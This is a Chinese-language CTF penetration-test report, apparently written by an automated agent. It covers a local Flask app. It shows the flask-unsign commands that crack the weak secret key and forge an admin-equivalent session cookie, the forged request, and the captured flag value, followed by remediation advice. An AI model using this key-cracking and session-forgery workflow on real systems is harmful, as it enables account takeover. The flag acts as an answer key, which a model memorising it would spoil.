@@ -1,0 +1,179 @@
+# 渗透测试报告
+
+## 1. 概述
+
+| 项目 | 内容 |
+|------|------|
+| 目标地址 | http://127.0.0.1:32829/ |
+| 测试类型 | Web 应用渗透测试 / CTF |
+| 测试结论 | Flag 已成功提取 |
+| Flag 值 | `flag{c4dd1b56-5d9f-4779-80e2-065f3aaa8665}` |
+| 漏洞类型 | Flask Session 伪造导致越权访问 (auth-bypass) |
+| 严重等级 | High |
+
+## 2. 目标环境识别
+
+通过首页响应头确认技术栈：
+
+- **Web 框架**: Flask
+- **WSGI 服务器**: Werkzeug/3.1.8
+- **运行环境**: Python/3.9.25
+- **渲染模式**: 服务端模板渲染 (Jinja2)，非 SPA
+- **认证机制**: Flask signed session cookie (itsdangerous URLSafeTimedSerializer)
+
+## 3. 攻击面清单
+
+| 端点 | 方法 | 功能 |
+|------|------|------|
+| `/` | POST | 用户名输入，提交后 302 至 `/password/<username>` |
+| `/password/<username>` | GET/POST | 密码输入页，隐藏字段包含 `username` 和 `user_id` |
+| `/dashboard` | GET | 认证后用户面板，展示用户信息 |
+| `/logout` | POST | 登出 |
+| `/static/css/bootstrap.min.css` | GET | 静态资源，无攻击价值 |
+
+## 4. 信息泄露发现
+
+### 4.1 测试账号泄露
+
+首页 HTML 源码中嵌入注释：
+
+```html
+<!-- TODO: Delete the testing account (test:test). -->
+```
+
+该注释暴露了一组有效凭据 `test:test`，可直接用于登录。
+
+### 4.2 用户枚举 (IDOR)
+
+`/password/<username>` 路径接受用户名作为路径参数。通过批量请求 19 个候选用户名，发现两个有效用户：
+
+| 用户名 | user_id | 显示名 | HTTP 状态 |
+|--------|---------|--------|-----------|
+| test | 10032 | John Doe | 200 |
+| flag | 10001 | Flag | 200 |
+
+其余 17 个候选均返回 302 重定向至 `/?error=User+not+found`。
+
+该端点无需任何认证即可访问，直接泄露用户身份信息，构成水平越权 (IDOR)。
+
+### 4.3 Session 结构暴露
+
+使用测试账号 `test:test` 登录后获得 session cookie：
+
+```
+eyJ1c2VyX2lkIjoiMTAwMzIifQ.as70zw.ftzfLVjqMMSDnE8hO9sdFrk9nBQ
+```
+
+Base64 解码 payload 部分：
+
+```json
+{"user_id":"10032"}
+```
+
+格式为 `payload.timestamp.signature`，符合 itsdangerous URLSafeTimedSerializer 输出结构。
+
+## 5. 漏洞利用过程
+
+### 5.1 参数篡改测试 (失败)
+
+| 测试方法 | 操作 | 结果 |
+|----------|------|------|
+| POST user_id 篡改 | `/password/test` 提交 user_id=10033 | 服务端拒绝，返回登录页 |
+| GET 参数注入 | `/dashboard?user_id=10033` | 响应与基线完全一致，参数被忽略 |
+| 路径型 IDOR | `/password/10001` 等数字路径 | 全部返回 302 User not found |
+| 弱口令尝试 | `/password/flag` + password=flag | 返回 "Incorrect password" |
+
+结论：服务端对 username + user_id 组合进行严格绑定校验，参数篡改路径不可行。
+
+### 5.2 Flask Secret Key 爆破 (成功)
+
+使用 `flask-unsign` 工具配合内置字典对已知有效 session 进行 HMAC 签名验证爆破：
+
+```
+flask-unsign --unsign --cookie "eyJ1c2VyX2lkIjoiMTAwMzIifQ.as70zw.ftzfLVjqMMSDnE8hO9sdFrk9nBQ" --wordlist <builtin>
+```
+
+- 字典规模：23552 项
+- 命中密钥：`your_secret_key`
+- Salt：`cookie-session` (Flask SecureCookieSessionInterface 默认值)
+
+### 5.3 Session 伪造
+
+使用恢复的密钥和正确 salt 签名新 session：
+
+```
+flask-unsign --sign --cookie "{'user_id': '10001', 'username': 'flag'}" --secret "your_secret_key"
+```
+
+生成伪造 cookie：
+
+```
+eyJ1c2VyX2lkIjoiMTAwMDEiLCJ1c2VybmFtZSI6ImZsYWcifQ.as749w.MBVRdU4LmmAWbDK4ETmRcfGHcKo
+```
+
+### 5.4 越权访问与 Flag 提取
+
+使用伪造 cookie 请求 `/dashboard`：
+
+**请求报文：**
+
+```http
+GET /dashboard HTTP/1.1
+Host: 127.0.0.1:32829
+User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36
+Cookie: session=eyJ1c2VyX2lkIjoiMTAwMDEiLCJ1c2VybmFtZSI6ImZsYWcifQ.as749w.MBVRdU4LmmAWbDK4ETmRcfGHcKo
+```
+
+**响应关键片段：**
+
+```html
+<h5 class="card-title">Welcome, Flag &#34;flag{c4dd1b56-5d9f-4779-80e2-065f3aaa8665}&#34;</h5>
+```
+
+Flag 提取成功。
+
+## 6. 漏洞分析
+
+### 6.1 根因
+
+Flask 应用将 `secret_key` 配置为弱值 `your_secret_key`，该值存在于公开字典中。攻击者仅需一个有效的 session cookie 样本即可离线恢复密钥，进而伪造任意用户身份的 session。
+
+### 6.2 CWE 映射
+
+| CWE | 描述 |
+|-----|------|
+| CWE-798 | 使用硬编码凭据 (secret_key) |
+| CWE-287 | 认证机制缺陷 (session 可伪造) |
+| CWE-639 | 通过用户控制键值的对象引用绕过授权 |
+
+### 6.3 风险落档
+
+已通过 `cybersecurity-risk` 工具落库，记录 ID: 876。
+
+## 7. 修复建议
+
+1. 更换 Flask `secret_key` 为密码学安全的随机值 (至少 128 位熵)
+2. 移除首页 HTML 中的测试账号注释
+3. 对 `/password/<username>` 端点增加认证要求或速率限制，防止用户枚举
+4. 考虑使用服务端 session 存储 (如 Redis) 替代客户端 signed cookie
+
+## 8. 执行统计
+
+| 子任务 | 工具调用次数 | 状态 |
+|--------|-------------|------|
+| 1-1 首页源码解析 | 3 | 完成 |
+| 1-2 目录枚举 | 1 | 完成 |
+| 1-3 静态资源分析 | 2 | 完成 |
+| 1-4 IDOR Fuzz | 6 | 完成 |
+| 1-5 Session 伪造 | 12 | 完成 |
+| **合计** | **24** | **全部完成** |
+
+## 9. 参考文件
+
+- `task_1_1_homepage_source_analysis_result_summary.txt`
+- `task_1_2_directory_enumeration_result_summary.txt`
+- `task_1_3_static_js_reverse_result_summary.txt`
+- `task_1_4_idor_param_fuzz_result_summary.txt`
+- `task_1_5_auth_state_bypass_result_summary.txt`
+- `http-request-1213876335.txt` (最终触发请求)
+- `http-response-1800107684.txt` (包含 flag 的响应)
